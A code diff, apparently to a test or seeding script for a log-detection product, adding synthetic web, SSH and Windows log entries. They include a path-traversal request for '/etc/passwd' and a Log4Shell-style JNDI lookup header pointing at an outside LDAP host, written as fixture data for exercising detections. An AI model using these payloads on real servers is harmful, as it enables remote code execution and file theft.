@@ -189,6 +189,91 @@ const longerTexts = (day: string): Delivery[] => [
   },
 ];
 
+/**
+ * What 0.4.3 began to see: a request with a method that nobody uses, a header behind a long
+ * address, a password that failed by keyboard-interactive, and two events that Windows writes
+ * with spaces at the end of a name and without names.
+ */
+const writtenAnotherWay = (day: string): Delivery[] => [
+  {
+    host: 'web-01',
+    source: 'nginx_access',
+    lines: [
+      `203.0.113.121 - - [${new Date(day).toUTCString().slice(5, 16).replaceAll(' ', '/')}:20:30:00 +0000] "GE.T /download?file=../../../../etc/passwd HTTP/1.1" 200 1843 "-" "curl/8.5.0"`,
+    ],
+  },
+  {
+    host: 'proxy-01',
+    source: 'caddy_access',
+    lines: [
+      JSON.stringify({
+        level: 'info',
+        ts: Date.parse(`${day}T20:35:00Z`) / 1000,
+        logger: 'http.log.access.log0',
+        msg: 'handled request',
+        request: {
+          remote_ip: '203.0.113.122',
+          remote_port: '53751',
+          client_ip: '203.0.113.122',
+          proto: 'HTTP/2.0',
+          method: 'GET',
+          host: 'shop.example.org',
+          uri: `/search?q=${'a'.repeat(9_000)}`,
+          headers: {
+            'User-Agent': ['Mozilla/5.0'],
+            'X-Shop': ['$' + '{jndi:ldap://198.51.100.80/a}'],
+          },
+        },
+        bytes_read: 0,
+        user_id: '',
+        duration: 0.002,
+        size: 142,
+        status: 200,
+      }),
+    ],
+  },
+  {
+    host: 'bastion-01',
+    source: 'linux_auth',
+    lines: [
+      `${day}T20:40:00.000000+00:00 bastion-01 sshd[4120]: error: PAM: Authentication failure for ana from 203.0.113.123`,
+    ],
+  },
+  {
+    host: 'ws-0187',
+    source: 'windows_event',
+    lines: [
+      JSON.stringify({
+        ProviderName: 'Microsoft-Windows-Security-Auditing',
+        EventID: 4624,
+        TimeCreated: `${day} 20:45:00 +0000`,
+        EventRecordID: 98301,
+        Channel: 'Security',
+        Computer: 'ws-0187',
+        EventData: {
+          SubjectUserSid: 'S-1-0-0',
+          TargetUserName: 'ana.quispe',
+          TargetDomainName: 'ACME',
+          LogonType: 3,
+          LogonProcessName: 'NtLmSsp ',
+          AuthenticationPackageName: 'NTLM',
+          KeyLength: 0,
+          IpAddress: '10.20.0.77',
+        },
+      }),
+      JSON.stringify({
+        ProviderName: 'MsiInstaller',
+        EventID: 1040,
+        TimeCreated: `${day} 20:46:00 +0000`,
+        EventRecordID: 5120,
+        Channel: 'Application',
+        Computer: 'ws-0187',
+        StringInserts: ['\\\\10.20.0.77\\public\\tool.msi', '4120', '(NULL)'],
+      }),
+    ],
+  },
+];
+
 const OWN_RULE = '6f1a2c3d-5b7e-4f80-9a1b-2c3d4e5f6071';
 /** A rule as somebody writes one in the dashboard. */
 const ownRule = (level: string) => `title: Somebody used sudo in the temporary folder
@@ -311,6 +396,7 @@ export async function fill(api: Api, version: string): Promise<Omit<Answers, 'se
     ...(since('0.2.0') ? otherMachines(iso(today - 3 * DAY_MS).slice(0, 10)) : []),
     ...(since('0.4.1') ? newerMachines(iso(today - 3 * DAY_MS).slice(0, 10)) : []),
     ...(since('0.4.2') ? longerTexts(iso(today - 3 * DAY_MS).slice(0, 10)) : []),
+    ...(since('0.4.3') ? writtenAnotherWay(iso(today - 3 * DAY_MS).slice(0, 10)) : []),
     ...deliveries(cut.slice(0, CUT_LINES)),
   ]) {
     await api.deliver(token, delivery);
